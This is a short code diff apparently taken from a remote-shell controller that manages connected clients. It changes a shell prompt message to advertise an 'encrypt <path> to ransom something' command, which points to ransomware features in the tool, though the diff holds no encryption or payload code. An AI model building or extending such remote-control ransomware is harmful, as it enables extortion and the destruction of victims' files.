@@ -24,7 +24,7 @@ def get_shell():
 
     try:
         print(
-            f"[*] Starting shell with client {selected_client_id}. Type 'quit' to exit"
+            f"[*] Starting shell with client {selected_client_id}. Type 'quit' to exit. Type encrypt <path> to ransom something"
         )
         open_shell(client_sock)
     except KeyboardInterrupt:
